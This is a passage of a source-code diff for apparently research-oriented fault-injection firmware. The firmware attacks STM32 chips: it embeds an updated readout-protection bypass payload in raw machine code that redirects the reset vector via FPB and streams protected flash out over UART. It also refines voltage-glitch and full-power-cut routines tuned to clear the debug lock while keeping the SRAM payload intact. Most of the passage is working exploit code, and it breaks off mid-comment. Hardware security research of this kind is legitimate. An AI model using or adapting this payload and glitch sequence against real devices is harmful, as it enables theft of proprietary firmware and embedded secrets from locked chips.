@@ -138,9 +138,9 @@ static const uint8_t f103_led_payload[] = {
 // Stage 1: Configures FPB to redirect reset vector fetch to SRAM stage2
 // Stage 2: Sends "RDP1" + CPUID (4B) + continuous flash via USART1 PA9 @ 115200 baud
 // Pico resets target when desired byte count received
-// Auto-generated from stm32_payloads/f1/rdp_bypass.S (804 bytes)
+// Auto-generated from stm32_payloads/f1/rdp_bypass.S (872 bytes)
 static const uint8_t f103_rdp_bypass_payload[] = {
-0x00, 0x50, 0x00, 0x20, 0x09, 0x00, 0x00, 0x20, 0x00, 0xbf, 0x00, 0xbf,
+  0x00, 0x50, 0x00, 0x20, 0x09, 0x00, 0x00, 0x20, 0x00, 0xbf, 0x00, 0xbf,
   0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf,
   0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf,
   0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf,
@@ -182,31 +182,37 @@ static const uint8_t f103_rdp_bypass_payload[] = {
   0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf,
   0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf,
   0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf,
-  0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x3c, 0x48, 0x01, 0x68,
+  0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x00, 0xbf, 0x4d, 0x48, 0x01, 0x68,
   0x51, 0xf0, 0x04, 0x01, 0x01, 0x60, 0x64, 0x22, 0x01, 0x3a, 0xfd, 0xd1,
-  0x39, 0x48, 0x01, 0x68, 0x21, 0xf4, 0x70, 0x01, 0x41, 0xf4, 0x00, 0x11,
-  0x01, 0x60, 0x37, 0x48, 0x37, 0x49, 0x08, 0x60, 0x37, 0x48, 0x03, 0x21,
-  0x01, 0x60, 0x20, 0x21, 0x41, 0x60, 0x05, 0x21, 0x81, 0x60, 0x35, 0x4c,
-  0x20, 0x20, 0x20, 0x60, 0xfe, 0xe7, 0x00, 0xbf, 0xdf, 0xf8, 0xcc, 0xd0,
-  0x2c, 0x48, 0x01, 0x68, 0x51, 0xf0, 0x04, 0x01, 0x41, 0xf4, 0x80, 0x41,
-  0x01, 0x60, 0x4c, 0xf2, 0x50, 0x32, 0x01, 0x3a, 0xfd, 0xd1, 0x28, 0x48,
+  0x4a, 0x48, 0x01, 0x68, 0x21, 0xf4, 0x70, 0x01, 0x41, 0xf4, 0x00, 0x11,
+  0x01, 0x60, 0x48, 0x48, 0x48, 0x49, 0x08, 0x60, 0x48, 0x48, 0x03, 0x21,
+  0x01, 0x60, 0x20, 0x21, 0x41, 0x60, 0x05, 0x21, 0x81, 0x60, 0x46, 0x4c,
+  0x20, 0x20, 0x20, 0x60, 0xfe, 0xe7, 0x00, 0xbf, 0xdf, 0xf8, 0x10, 0xd1,
+  0x3d, 0x48, 0x01, 0x68, 0x51, 0xf0, 0x04, 0x01, 0x41, 0xf4, 0x80, 0x41,
+  0x01, 0x60, 0x4c, 0xf2, 0x50, 0x32, 0x01, 0x3a, 0xfd, 0xd1, 0x39, 0x48,
   0x01, 0x68, 0x21, 0xf4, 0x70, 0x01, 0x41, 0xf4, 0x00, 0x11, 0x01, 0x60,
-  0x28, 0x4c, 0x20, 0x20, 0x20, 0x60, 0x29, 0x48, 0x01, 0x68, 0x21, 0xf0,
-  0xf0, 0x01, 0x41, 0xf0, 0xa0, 0x01, 0x01, 0x60, 0x26, 0x48, 0x45, 0x21,
-  0x01, 0x60, 0x26, 0x48, 0x42, 0xf2, 0x08, 0x01, 0x01, 0x60, 0xc8, 0x22,
-  0x01, 0x3a, 0xfd, 0xd1, 0x23, 0x4c, 0x52, 0x20, 0x00, 0xf0, 0x28, 0xf8,
-  0x44, 0x20, 0x00, 0xf0, 0x25, 0xf8, 0x50, 0x20, 0x00, 0xf0, 0x22, 0xf8,
-  0x31, 0x20, 0x00, 0xf0, 0x1f, 0xf8, 0x1e, 0x4d, 0x2b, 0x68, 0x18, 0x46,
-  0x00, 0xf0, 0x1a, 0xf8, 0x18, 0x0a, 0x00, 0xf0, 0x17, 0xf8, 0x18, 0x0c,
-  0x00, 0xf0, 0x14, 0xf8, 0x18, 0x0e, 0x00, 0xf0, 0x11, 0xf8, 0x4f, 0xf0,
-  0x00, 0x65, 0x2b, 0x68, 0x18, 0x46, 0x00, 0xf0, 0x0b, 0xf8, 0x18, 0x0a,
-  0x00, 0xf0, 0x08, 0xf8, 0x18, 0x0c, 0x00, 0xf0, 0x05, 0xf8, 0x18, 0x0e,
-  0x00, 0xf0, 0x02, 0xf8, 0x04, 0x35, 0xf0, 0xe7, 0x00, 0xf0, 0xff, 0x00,
-  0x21, 0x68, 0x11, 0xf0, 0x80, 0x0f, 0xfb, 0xd0, 0x60, 0x60, 0x70, 0x47,
-  0x18, 0x10, 0x02, 0x40, 0x00, 0x08, 0x01, 0x40, 0x3d, 0x02, 0x00, 0x20,
-  0x20, 0x00, 0x00, 0x20, 0x00, 0x20, 0x00, 0xe0, 0x10, 0x08, 0x01, 0x40,
-  0x00, 0x50, 0x00, 0x20, 0x04, 0x08, 0x01, 0x40, 0x08, 0x38, 0x01, 0x40,
-  0x0c, 0x38, 0x01, 0x40, 0x00, 0x38, 0x01, 0x40, 0x00, 0xed, 0x00, 0xe0,
+  0x39, 0x4c, 0x20, 0x20, 0x20, 0x60, 0x3a, 0x48, 0x01, 0x68, 0x21, 0xf0,
+  0xf0, 0x01, 0x41, 0xf0, 0xa0, 0x01, 0x21, 0xf4, 0x70, 0x61, 0x41, 0xf4,
+  0x80, 0x61, 0x01, 0x60, 0x35, 0x48, 0x45, 0x21, 0x01, 0x60, 0x35, 0x48,
+  0x42, 0xf2, 0x0c, 0x01, 0x01, 0x60, 0xc8, 0x22, 0x01, 0x3a, 0xfd, 0xd1,
+  0x32, 0x4c, 0x52, 0x20, 0x00, 0xf0, 0x3d, 0xf8, 0x44, 0x20, 0x00, 0xf0,
+  0x3a, 0xf8, 0x50, 0x20, 0x00, 0xf0, 0x37, 0xf8, 0x31, 0x20, 0x00, 0xf0,
+  0x34, 0xf8, 0x2d, 0x4d, 0x2b, 0x68, 0x18, 0x46, 0x00, 0xf0, 0x2f, 0xf8,
+  0x18, 0x0a, 0x00, 0xf0, 0x2c, 0xf8, 0x18, 0x0c, 0x00, 0xf0, 0x29, 0xf8,
+  0x18, 0x0e, 0x00, 0xf0, 0x26, 0xf8, 0x4f, 0xf0, 0x00, 0x65, 0x00, 0xf0,
+  0x2a, 0xf8, 0x2b, 0x68, 0x00, 0xf0, 0x0e, 0xf8, 0x04, 0x35, 0x2b, 0x68,
+  0x00, 0xf0, 0x0a, 0xf8, 0x04, 0x35, 0x2b, 0x68, 0x00, 0xf0, 0x06, 0xf8,
+  0x04, 0x35, 0x2b, 0x68, 0x00, 0xf0, 0x02, 0xf8, 0x04, 0x35, 0xec, 0xe7,
+  0x08, 0xb5, 0x18, 0x46, 0x00, 0xf0, 0x0d, 0xf8, 0x00, 0x9b, 0x18, 0x0a,
+  0x00, 0xf0, 0x09, 0xf8, 0x00, 0x9b, 0x18, 0x0c, 0x00, 0xf0, 0x05, 0xf8,
+  0x00, 0x9b, 0x18, 0x0e, 0x00, 0xf0, 0x01, 0xf8, 0x08, 0xbd, 0x00, 0xf0,
+  0xff, 0x00, 0x21, 0x68, 0x11, 0xf0, 0x80, 0x0f, 0xfb, 0xd0, 0x60, 0x60,
+  0x70, 0x47, 0x21, 0x68, 0x11, 0xf0, 0x20, 0x0f, 0xfb, 0xd0, 0x60, 0x68,
+  0x00, 0xf0, 0xff, 0x00, 0x70, 0x47, 0x00, 0x00, 0x18, 0x10, 0x02, 0x40,
+  0x00, 0x08, 0x01, 0x40, 0x3d, 0x02, 0x00, 0x20, 0x20, 0x00, 0x00, 0x20,
+  0x00, 0x20, 0x00, 0xe0, 0x10, 0x08, 0x01, 0x40, 0x00, 0x50, 0x00, 0x20,
+  0x04, 0x08, 0x01, 0x40, 0x08, 0x38, 0x01, 0x40, 0x0c, 0x38, 0x01, 0x40,
+  0x00, 0x38, 0x01, 0x40, 0x00, 0xed, 0x00, 0xe0
 };
 
 // Diagnostic variant of RDP bypass payload (896 bytes)
@@ -1082,6 +1088,27 @@ void target_uart_init(uint8_t tx_pin, uint8_t rx_pin, uint32_t baud) {
                     TARGET_UART_TX_PIN, TARGET_UART_RX_PIN, baud);
 }
 
+// Prepare UART1 for AN3155 bootloader traffic driven from the CLI (TARGET SEND /
+// TARGET RESPONSE) rather than from TARGET SYNC. `target_enter_bootloader()` does
+// this inline, but the raw bridge never did: after a (re)init — or late enough that
+// the routed TX line has already gone quiet — the first byte is what the
+// *autobauding* STM32 ROM latches onto. Without a clean idle-high gap the auto-baud
+// divisor is measured off the function-switch glitch instead of the 0x7F start bit,
+// so the sync byte is mis-sampled and the ROM never answers.
+//
+// `settle` flushes the RX FIFO after the idle gap (use it whenever the target may
+// still be powered from a previous session, e.g. a fresh host/CLI session that did
+// not power the rail itself); without it only the idle gap is enforced.
+void target_uart_prepare_bootloader(bool settle) {
+    target_uart_ensure_active();
+    uart_set_irq_enables(TARGET_UART_ID, false, false);   // blocking bridge owns RX
+    if (settle) {
+        sleep_ms(BOOTLOADER_UART_SETTLE_MS);
+        while (uart_is_readable(TARGET_UART_ID))
+            uart_getc(TARGET_UART_ID);
+    }
+}
+
 // Diagnostic-payload listener used by the glitch/payload routines: UART1 on GP4/5
 // at 115200 8N1 with the RX IRQ OFF (callers poll the FIFO). Goes through the mux
 // so GRBL/PSU pins are released; it used to re-init UART1 behind every owner's back.
@@ -1158,11 +1185,9 @@ void target_uart_send_string(const char *str) {
 }
 
 void target_uart_send_hex(const char *hex_str) {
-    // Ensure UART1 is on the target pins (re-claims from GRBL if needed).
-    target_uart_ensure_active();
-
-    // Disable UART RX interrupt
-    uart_set_irq_enables(TARGET_UART_ID, false, false);
+    // Ensure UART1 is on the target pins (re-claims from GRBL if needed) and give
+    // a bootloader an idle-high line to auto-baud on before the first byte.
+    target_uart_prepare_bootloader(target_is_stm32(current_target_type));
 
     // Parse hex string and send bytes
     const char *p = hex_str;
@@ -1339,7 +1364,12 @@ void target_uart_terminal(bool send_autobaud) {
     target_uart_ensure_active();
 
     // Apply the console line settings (overriding any bootloader-left parity).
+    // Clear the RX path first: re-initialising a PL011 leaves glitch bytes in the
+    // FIFO, and the session loop reads the FIFO directly (no RX IRQ to filter them),
+    // so one stale byte would be relayed to the host as trailing noise.
     uart_mux_set_line(UART_OWNER_TARGET, console_baud, console_bits, console_parity, console_stop);
+    while (uart_is_readable(TARGET_UART_ID))
+        (void)uart_getc(TARGET_UART_ID);
 
     uart_cli_printf("OK: TARGET TERM @ %u %s on GP%u/GP%u. Press Ctrl-] to exit.\r\n",
                     console_baud, target_uart_get_console_format(),
@@ -1348,17 +1378,48 @@ void target_uart_terminal(bool send_autobaud) {
     // Poll the RX FIFO directly for the session; silence the trigger IRQ.
     uart_set_irq_enables(TARGET_UART_ID, false, false);
 
-    // Autobaud handshake: send 0x7F so an autobaud target locks to our rate.
+    // Autobaud handshake: send 0x7F so an autobaud target locks to our rate, then
+    // read the answer back HERE (the session loop below is what ferries bytes, and
+    // it must not race a synchronous reply through the CLI's separate USB stream).
+    // An STM32 ROM answers 0x79 (ACK) and occasionally also 0x1F if a second sync
+    // byte is sent - kept in order and reported as-is.
     if (send_autobaud) {
+        while (uart_is_readable(TARGET_UART_ID))     // stale bytes from before
+            (void)uart_getc(TARGET_UART_ID);
         uart_putc_raw(TARGET_UART_ID, 0x7F);
         uart_tx_wait_blocking(TARGET_UART_ID);
-        uart_cli_printf("OK: sent 0x7F autobaud sync at %u baud\r\n", console_baud);
+        uint8_t reply[4];
+        uint reply_len = 0;
+        uint64_t deadline = time_us_64() + 500000;   // 500 ms is plenty for an ACK
+        while (time_us_64() < deadline && reply_len < sizeof(reply)) {
+            if (uart_is_readable(TARGET_UART_ID))
+                reply[reply_len++] = uart_getc(TARGET_UART_ID);
+        }
+        if (reply_len) {
+            uart_cli_printf("OK: sent 0x7F autobaud sync at %u baud, reply", console_baud);
+            for (uint i = 0; i < reply_len; i++)
+                uart_cli_printf(" %02X", reply[i]);
+            uart_cli_send("\r\n");
+        } else {
+            uart_cli_printf("OK: sent 0x7F autobaud sync at %u baud\r\n", console_baud);
+        }
     }
+
+    // Session start signpost. The host must switch its *own* line format to match
+    // (the bootloader line is 8E1, the console 8N1), and it cannot tell "line is
+    // idle" from "bytes are on the way" otherwise. Emitted in whatever format this
+    // CLI link is already using, and only after the banner: anything the host sees
+    // AFTER this is the raw target stream.
+    uart_cli_send("\r\nRAIDEN-TERM-READY\r\n");
 
     for (;;) {
         // target -> host (drain everything available this pass)
         while (uart_is_readable(TARGET_UART_ID)) {
-            putchar_raw((char)uart_getc(TARGET_UART_ID));
+            uint8_t b = uart_getc(TARGET_UART_ID);
+            if (debug_mode) {
+                uart_cli_printf("[TERM RX] %02X\r\n", b);
+            }
+            putchar_raw((char)b);
         }
 
         // host -> target (one char per pass; escape leaves the session)
@@ -1366,6 +1427,9 @@ void target_uart_terminal(bool send_autobaud) {
         if (c != PICO_ERROR_TIMEOUT) {
             if (c == TARGET_TERM_ESCAPE) {
                 break;
+            }
+            if (debug_mode) {
+                uart_cli_printf("[TERM TX] %02X\r\n", (uint8_t)c);
             }
             uart_putc_raw(TARGET_UART_ID, (uint8_t)c);
         }
@@ -1841,6 +1905,11 @@ static bool power_group_glitch_blocked(void) {
 // Optimal threshold: highest sweep threshold where BOR triggered AND SRAM survived
 static float sweep_optimal_thresh = 0;
 static bool sweep_calibrated = false;
+// Post-threshold brownout hold the BYPASS launch applies (the "dwell"): a brief
+// overshoot just into reset that keeps time-below-floor short so SRAM survives.
+// Default 50us = the historical hardcoded value; the short-dwell 2nd pass of the
+// retention sweep may refine it to the shortest dwell that resets AND retains.
+static uint32_t sweep_optimal_dwell_us = 50;
 
 static void adc_power_init(void) {
     adc_init();
@@ -2013,17 +2082,7 @@ static const stm32_target_info_t *ensure_target_type(void) {
     swd_deinit();
 
     uint16_t dev_id = dbg_id & 0xFFF;
-    target_type_t auto_tt = TARGET_NONE;
-    switch (dev_id) {
-        case 0x410: case 0x412: case 0x414: case 0x430:
-            auto_tt = TARGET_STM32F1; break;
-        case 0x438:
-            auto_tt = TARGET_STM32F3; break;
-        case 0x413: case 0x419: case 0x421: case 0x423: case 0x433:
-            auto_tt = TARGET_STM32F4; break;
-        case 0x415: case 0x435: case 0x462: case 0x464: case 0x461:
-            auto_tt = TARGET_STM32L4; break;
-    }
+    target_type_t auto_tt = stm32_family_from_dev_id(dev_id);
     if (auto_tt == TARGET_NONE) {
         uart_cli_printf("ERROR: Unknown DEV_ID 0x%03X. Set target manually\r\n", dev_id);
         return NULL;
@@ -2307,24 +2366,162 @@ void target_power_sweep(void) {
         uart_cli_send("\r\nBOR not triggered during sweep\r\n");
     }
 
-    // Derive optimal glitch threshold from sweep results
-    // Viable range = thresholds where BOR triggered AND SRAM fully survived.
-    // Lowest viable is the most aggressive (closest to SRAM corruption);
-    // highest viable barely trips BOR. Pick the midpoint for reliability.
+    // Derive optimal glitch threshold from sweep results.
+    // Viable range = thresholds where reset triggered AND SRAM fully survived.
+    // Do NOT pick the midpoint: with BOR set above the retention floor, the reset
+    // is asserted only while the rail is below the BOR level, so a shallow (mid-
+    // range) dip gives too BRIEF a reset for a clean cold boot from SRAM and stage 1
+    // never launches (observed on the F407: midpoint 2.14V -> Vmin 1.91V ->
+    // stage1 did-NOT-run). The deep end stays below BOR longer -> longer, clean
+    // reset -> reliable launch. The very bottom sits one step from the SRAM-
+    // corruption cliff, so pick ONE STEP UP from the window bottom: the working
+    // deep end, with a step of retention margin.
     {
-        float vmin = 0, vmax = 0;
-        for (uint32_t i = 0; i < result_count; i++) {
+        uint32_t lo_thr = 0, oneup_thr = 0;   // ADC counts
+        for (uint32_t i = 0; i < result_count; i++)
             if (results[i].nrst && results[i].good == SRAM_TEST_WORDS) {
-                float v = results[i].thresh * 3.3f / 4095.0f;
-                if (vmin == 0 || v < vmin) vmin = v;
-                if (v > vmax) vmax = v;
+                uint32_t t = results[i].thresh;
+                if (lo_thr == 0 || t < lo_thr) lo_thr = t;
+            }
+        if (lo_thr > 0) {
+            // Smallest viable threshold strictly above the bottom = one step up.
+            for (uint32_t i = 0; i < result_count; i++)
+                if (results[i].nrst && results[i].good == SRAM_TEST_WORDS) {
+                    uint32_t t = results[i].thresh;
+                    if (t > lo_thr && (oneup_thr == 0 || t < oneup_thr)) oneup_thr = t;
+                }
+            uint32_t pick = oneup_thr ? oneup_thr : lo_thr;  // only one viable row -> use it
+            sweep_optimal_thresh = pick * 3.3f / 4095.0f;
+            sweep_calibrated = true;
+            uart_cli_printf("\r\nCalibration saved: optimal threshold=%.2fV (one step up from window bottom %.2fV)\r\n",
+                            sweep_optimal_thresh, lo_thr * 3.3f / 4095.0f);
+        }
+    }
+
+    // === Short-dwell second pass ===============================================
+    // The primary pass gates with NO post-threshold hold, so to trip a reset it
+    // must gate DEEP — a slow single-pin ramp that lingers below the SRAM-retention
+    // floor the whole way down and wipes SRAM before the core resets. That can leave
+    // NO reset-with-retention window at all (e.g. F407: reset only at Vmin<=1.69V,
+    // 0/256 there, while 1.77V retains but never resets). The real BYPASS launch
+    // instead gates SHALLOW (at the floor) and adds a brief post-threshold DWELL:
+    // the rail overshoots just into reset and recovers fast, so time-below-floor is
+    // short and SRAM survives (F407: gate 1.80V + 50us -> Vmin 1.59V, reset AND
+    // retained). So when the primary pass found no window, re-probe that operating
+    // point here — fix the gate at the retention floor and sweep the post-threshold
+    // dwell from short upward, taking the SHORTEST dwell that resets AND retains.
+    if (!sweep_calibrated) {
+        // Floor = highest Vmin that fully retained and did NOT reset.
+        uint32_t floor_thresh = 0; float floor_v = 0;
+        for (uint32_t i = 0; i < result_count; i++) {
+            if (!results[i].nrst && results[i].good == SRAM_TEST_WORDS) {
+                float v = results[i].vmin_raw * 3.3f / 4095.0f;
+                if (v > floor_v) { floor_v = v; floor_thresh = results[i].thresh; }
             }
         }
-        if (vmin > 0) {
-            sweep_optimal_thresh = (vmin + vmax) / 2.0f;
-            sweep_calibrated = true;
-            uart_cli_printf("\r\nCalibration saved: optimal threshold=%.2fV (midpoint of %.2f-%.2fV viable range)\r\n",
-                            sweep_optimal_thresh, vmin, vmax);
+        if (floor_thresh == 0) {
+            uart_cli_send("\r\nShort-dwell 2nd pass skipped: no clean-retention floor in pass 1\r\n");
+        } else {
+            static const uint32_t dwell_sched[] = { 10, 20, 40, 60, 100, 150, 200, 300 };
+            const uint32_t n_dwell = sizeof(dwell_sched) / sizeof(dwell_sched[0]);
+            uart_cli_printf("\r\n=== Short-dwell 2nd pass (gate %.2fV, sweeping post-thresh dwell) ===\r\n",
+                            floor_thresh * 3.3f / 4095.0f);
+            uart_cli_send("Dwell(us)  Vmin(V)  NRST  Retained\r\n");
+            uart_cli_send("---------  -------  ----  --------\r\n");
+            uint32_t sd_corrupt = 0;
+            for (uint32_t di = 0; di < n_dwell; di++) {
+                uint32_t dwell = dwell_sched[di];
+
+                // SWD connect + halt + write pattern (retry once with a power cycle).
+                swd_init();
+                bool ok = false;
+                for (int attempt = 0; attempt < 2; attempt++) {
+                    if (swd_connect() && swd_halt() &&
+                        sram_test_write_pattern(sram_base) == 0) { ok = true; break; }
+                    swd_deinit();
+                    gpio_clr_mask(POWER_MASK); sleep_ms(200);
+                    gpio_set_mask(POWER_MASK); sleep_ms(200);
+                    swd_init();
+                }
+                if (!ok) {
+                    swd_deinit();
+                    uart_cli_printf("  %5lu     setup-FAIL\r\n", (unsigned long)dwell);
+                    continue;
+                }
+                swd_deinit();
+                gpio_init(reset_pin);
+                gpio_set_dir(reset_pin, GPIO_IN);
+                gpio_pull_up(reset_pin);
+
+                // Glitch: gate POWER_PIN1 to the floor, hold `dwell` us, restore —
+                // mirrors the BYPASS brownout branch exactly (same discharge, same
+                // post-threshold dwell semantics) so a hit here is attack-usable.
+                nrst_irq_arm();
+                gpio_set_dir(POWER_PIN2, GPIO_IN); gpio_set_dir(POWER_PIN3, GPIO_IN);
+                gpio_disable_pulls(POWER_PIN2); gpio_disable_pulls(POWER_PIN3);
+                adc_select_input(ADC_POWER_CHAN);
+                uint16_t vmin_raw = 4095; bool thr = true;
+                uint64_t t0 = time_us_64();
+                gpio_clr_mask(1u << POWER_PIN1);
+                while (true) {
+                    uint16_t val = adc_read();
+                    if (val < vmin_raw) vmin_raw = val;
+                    if (val <= floor_thresh) break;
+                    if (time_us_64() - t0 > 500000) { thr = false; break; }
+                }
+                if (thr) {
+                    uint64_t de = time_us_64() + dwell;
+                    while (time_us_64() < de) {
+                        uint16_t val = adc_read();
+                        if (val < vmin_raw) vmin_raw = val;
+                    }
+                }
+                gpio_set_dir(POWER_PIN2, GPIO_OUT); gpio_set_dir(POWER_PIN3, GPIO_OUT);
+                gpio_set_mask(POWER_MASK);
+                bool nrst = false;
+                for (int i = 0; i < 5000; i++) {
+                    if (!gpio_get(reset_pin)) { nrst = true; break; }
+                    sleep_us(10);
+                }
+                nrst_irq_disarm();
+                if (!nrst && nrst_irq_fired) nrst = true;
+                sleep_ms(50);
+
+                // Read back retention.
+                swd_init();
+                int good = -1;
+                if (swd_connect() && swd_halt())
+                    good = sram_test_read_pattern(sram_base);
+                swd_deinit();
+
+                uart_cli_printf("  %5lu     %.2fV    %s   ",
+                                (unsigned long)dwell, vmin_raw * 3.3f / 4095.0f,
+                                nrst ? "Y" : "N");
+                if (good < 0) uart_cli_send("FAIL\r\n");
+                else          uart_cli_printf("%d/%d\r\n", good, SRAM_TEST_WORDS);
+
+                if (good < 0) {   // recover a wedged target
+                    gpio_clr_mask(POWER_MASK); sleep_ms(200);
+                    gpio_set_mask(POWER_MASK); sleep_ms(200);
+                }
+
+                // Shortest dwell that resets AND fully retains wins.
+                if (nrst && good == SRAM_TEST_WORDS) {
+                    sweep_optimal_thresh = floor_thresh * 3.3f / 4095.0f;
+                    sweep_optimal_dwell_us = dwell;
+                    sweep_calibrated = true;
+                    uart_cli_printf("Calibration saved: threshold=%.2fV, dwell=%luus (short-dwell 2nd pass)\r\n",
+                                    sweep_optimal_thresh, (unsigned long)dwell);
+                    break;
+                }
+                if (good >= 0 && good < SRAM_TEST_WORDS && ++sd_corrupt >= 8) {
+                    uart_cli_send("*** 8 corruption events, stopping 2nd pass ***\r\n");
+                    break;
+                }
+                sleep_ms(200);
+            }
+            if (!sweep_calibrated)
+                uart_cli_send("Short-dwell 2nd pass: no reset-with-retention dwell found\r\n");
         }
     }
 
@@ -3003,26 +3200,59 @@ void target_power_bypass(uint32_t max_attempts, uint32_t dump_bytes, uint32_t gl
         gr.nrst_went_low = false;
         gr.thresh_reached = true;
 
-        uint64_t t0 = time_us_64();
-        gpio_clr_mask(1u << POWER_PIN1);
-
-        while (true) {
-            uint16_t val = adc_read();
-            if (val < gr.vmin_raw) gr.vmin_raw = val;
-            if (val <= thresh) break;
-            if (time_us_64() - t0 > 500000) { gr.thresh_reached = false; break; }
+        // INVESTIGATION: full-cut (VDD->0, clears the condition-1 debug lock) vs the
+        // F1-style ADC brownout (shallow, retains SRAM but may NOT clear the lock).
+        // glitch_mv in [1,999] => full cut of glitch_mv microseconds; else brownout.
+        bool fullcut = (glitch_mv >= 1 && glitch_mv <= 999);
+        if (fullcut) {
+            // Hi-Z BOOT0/1 + UART TX (the rail's driven back-feeders) so VDD can
+            // actually collapse to ~0 (a true power-on reset, the only thing that
+            // clears the SWD-set debug lock); sink the power pins; hold; then restore
+            // BOOT0/1 HIGH (so it re-boots from SRAM) and power. Brief => VCAP/SRAM
+            // retention keeps the uploaded payload alive across the cut.
+            gpio_set_dir(BOOT0_PIN, GPIO_IN);
+            gpio_set_dir(BOOT1_PIN, GPIO_IN);
+            gpio_set_dir(TARGET_UART_TX_PIN, GPIO_IN);
+            gpio_set_dir(POWER_PIN1, GPIO_OUT);
+            gpio_set_dir(POWER_PIN2, GPIO_OUT);
+            gpio_set_dir(POWER_PIN3, GPIO_OUT);
+            gpio_clr_mask(POWER_MASK);
+            uint64_t t0 = time_us_64();
+            uint16_t vlo = 4095;
+            while (time_us_64() - t0 < glitch_mv) {
+                uint16_t v = adc_read(); if (v < vlo) vlo = v;
+            }
+            gr.vmin_raw = vlo;
+            gpio_set_dir(BOOT0_PIN, GPIO_OUT); gpio_put(BOOT0_PIN, 1);
+            gpio_set_dir(BOOT1_PIN, GPIO_OUT); gpio_put(BOOT1_PIN, 1);
+            gpio_set_dir(TARGET_UART_TX_PIN, GPIO_OUT); gpio_put(TARGET_UART_TX_PIN, 1);
+            gpio_set_mask(POWER_MASK);
+            gr.glitch_us = (uint32_t)(time_us_64() - t0);
+            gr.nrst_went_low = true;   // a full VDD cut always PORs
+        } else {
+            // F1-style ADC-gated brownout: dip only to the sweep threshold (shallow,
+            // above the ~1.77V SRAM-retention floor) to trip BOR/POR, hold, restore.
+            uint64_t t0 = time_us_64();
+            gpio_clr_mask(1u << POWER_PIN1);
+            while (true) {
+                uint16_t val = adc_read();
+                if (val < gr.vmin_raw) gr.vmin_raw = val;
+                if (val <= thresh) break;
+                if (time_us_64() - t0 > 500000) { gr.thresh_reached = false; break; }
+            }
+            if (gr.thresh_reached) {
+                // Post-threshold dwell = brief overshoot into reset; short so time
+                // below the SRAM-retention floor stays minimal. Refined by the
+                // retention sweep's short-dwell 2nd pass when it runs (else 50us).
+                sleep_us(sweep_optimal_dwell_us);
+                uint16_t val = adc_read();
+                if (val < gr.vmin_raw) gr.vmin_raw = val;
+            }
+            gpio_set_dir(POWER_PIN2, GPIO_OUT);
+            gpio_set_dir(POWER_PIN3, GPIO_OUT);
+            gpio_set_mask(POWER_MASK);
+            gr.glitch_us = (uint32_t)(time_us_64() - t0);
         }
-
-        if (gr.thresh_reached) {
-            sleep_us(50);
-            uint16_t val = adc_read();
-            if (val < gr.vmin_raw) gr.vmin_raw = val;
-        }
-
-        gpio_set_dir(POWER_PIN2, GPIO_OUT);
-        gpio_set_dir(POWER_PIN3, GPIO_OUT);
-        gpio_set_mask(POWER_MASK);
-        gr.glitch_us = (uint32_t)(time_us_64() - t0);
 
         for (int i = 0; i < 5000; i++) {
             if (!gpio_get(reset_pin)) { gr.nrst_went_low = true; break; }
@@ -3065,33 +3295,67 @@ void target_power_bypass(uint32_t max_attempts, uint32_t dump_bytes, uint32_t gl
     // Init UART1 for RX at 115200 baud (matches payload USART1 config)
     target_uart_listen_raw();
 
-    // === Step 5: Set BOOT0=0, pulse nRST — stage 2 sends flash via UART ===
-    // Matches Joe Grand's stm32-fault-injection notebook (cell 30): BOOT0=LOW,
-    // BOOT1 stays HIGH, nRST held LOW ~50ms, then DRIVEN high (not released to a
-    // pull-up), ~100ms settle before reading.
-    uart_cli_send("[5] Setting BOOT0=LOW (flash boot), pulsing nRST (JG timing)...\r\n");
-    uart_cli_send("[6] Receiving flash dump via UART...\r\n");
+    // === STAGE-1 DETECTOR: scan for the "S1" marker before the stage-2 reset ===
+    // Proves in-band (no SWD) that stage 1 ran AND that the SRAM payload survived the
+    // launch — essential when tuning the stage-1 reset (POR vs brownout, depth/width).
+    {
+        uart_hw_t *d1 = uart_get_hw(TARGET_UART_ID);
+        while (!(d1->fr & (1u << 4))) (void)d1->dr;      // drain stale
+        uint8_t s1st = 0; bool s1 = false; uint32_t s1b = 0;
+        uint64_t t1 = time_us_64() + 1200000;
+        while (time_us_64() < t1) {
+            if (!(d1->fr & (1u << 4))) {
+                uint8_t c = (uint8_t)(d1->dr & 0xFF); s1b++;
+                if (s1st == 0 && c == 'S') s1st = 1;
+                else if (s1st == 1 && c == '1') { s1 = true; break; }
+                else s1st = (c == 'S') ? 1 : 0;
+            }
+        }
+        uart_cli_printf("STAGE1-DETECT: uart_bytes=%lu marker=%s => stage1 %s\r\n",
+                        (unsigned long)s1b, s1 ? "S1" : "none",
+                        s1 ? "RAN" : "did-NOT-run");
+    }
+
+    // === Step 5: Flash-boot + warm nRST — FPB remaps the reset vector to stage 2 ===
+    uart_cli_send("[5] BOOT0=0 + warm nRST pulse to launch stage2 (FPB preserved -> redirect)...\r\n");
     gpio_put(BOOT0_PIN, 0);
-    /* BOOT1 left HIGH (matches JG tio3=True; BOOT0=0 makes flash-boot anyway) */
+    /* BOOT1 left HIGH — BOOT0=0 forces flash boot regardless */
     sleep_ms(10);
 
-    // Drain FIFO before reset
+    // Drain any stale RX before the reset
     while (uart_is_readable(TARGET_UART_ID))
         uart_getc(TARGET_UART_ID);
 
-    // Pulse nRST — system reset preserves FPB. Match JG: 50ms low, drive high.
-    gpio_init(reset_pin);
-    gpio_set_dir(reset_pin, GPIO_OUT);
-    gpio_put(reset_pin, 0);
-    sleep_ms(50);
-    gpio_put(reset_pin, 1);       // drive HIGH (do not release to pull-up)
-    sleep_ms(100);                // settle before reading, like JG's time.sleep(0.1)
+    {
+        // Stage 2 must NOT be a brownout: a power dip is a COLD reset that zeroes the
+        // FPB (FP_CTRL/comparators) stage 1 armed, so the reset-vector remap is lost and
+        // the core boots the real (blank) flash vector -> hardfault. A warm nRST pin pulse
+        // re-boots the core from flash (BOOT0=0 now) while the debug/FPB domain — and SRAM —
